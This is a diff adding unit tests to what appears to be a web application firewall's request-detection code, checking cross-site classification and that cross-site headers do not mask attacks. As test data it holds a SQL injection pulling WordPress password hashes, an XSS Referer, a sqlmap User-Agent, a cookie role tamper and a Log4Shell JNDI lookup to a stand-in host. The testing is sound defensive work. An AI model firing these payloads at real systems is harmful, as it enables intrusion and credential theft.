@@ -59,4 +59,35 @@ final class RequestInputTest extends TestCase
         $post = array_fill(0, 20, $pad . $pad) + ['q' => "1' or 1=1-- "];
         $this->t->assertEquals("1' or 1=1-- ", RequestInput::post($this->createRequest(['method' => 'POST', 'postData' => $post]))['q'] ?? null);
     }
+
+    public function testOnlyWhatAPageCanSendIsCrossSite(): void
+    {
+        $sent = fn (string $method, string $type): bool => $this->createRequest(
+            ['method' => $method, 'headers' => ['Sec-Fetch-Site' => 'cross-site', 'Content-Type' => $type]]
+        )->isCrossSite();
+
+        $this->t->assertTrue($sent('GET', ''));
+        $this->t->assertTrue($sent('POST', 'application/x-www-form-urlencoded; charset=UTF-8'));
+        $this->t->assertTrue($sent('POST', 'multipart/form-data; boundary=x'));
+        $this->t->assertFalse($sent('POST', 'application/json'));
+        $this->t->assertFalse($sent('PUT', 'text/plain'));
+    }
+
+    public function testCrossSiteHeaderHidesNoAttackTool(): void
+    {
+        $byOtherSite = function (array $options): bool {
+            $options['headers'] = ($options['headers'] ?? []) + ['Sec-Fetch-Site' => 'cross-site'];
+            $request = $this->createRequest($options + ['uri' => '/?id=1%27%20UNION%20SELECT%20user_pass%20FROM%20wp_users--']);
+
+            return DetectionPipeline::isCausedByOtherSite($request, DetectionPipeline::createDefault()->analyze($request));
+        };
+
+        $chrome = ['User-Agent' => 'Mozilla/5.0 (Windows NT 10.0; Win64; x64) AppleWebKit/537.36 (KHTML, like Gecko) Chrome/141.0.0.0 Safari/537.36'];
+        $this->t->assertTrue($byOtherSite(['headers' => $chrome + ['Referer' => 'https://evil.example.net/?q=<script>', 'Accept' => 'text/html']]));
+        $this->t->assertTrue($byOtherSite(['headers' => $chrome, 'method' => 'POST', 'uri' => '/wp-login.php', 'postData' => ['log' => 'admin', 'pwd' => 'admin']]));
+
+        $this->t->assertFalse($byOtherSite(['headers' => ['User-Agent' => 'sqlmap/1.8#stable (https://sqlmap.org)']]), 'User-Agent');
+        $this->t->assertFalse($byOtherSite(['headers' => $chrome + ['Cookie' => 'role=admin'], 'cookies' => ['role' => 'admin']]), 'Cookie');
+        $this->t->assertFalse($byOtherSite(['headers' => $chrome + ['X-Api-Version' => '$' . '{jndi:ldap://evil.example.net/a}']]), 'other header');
+    }
 }
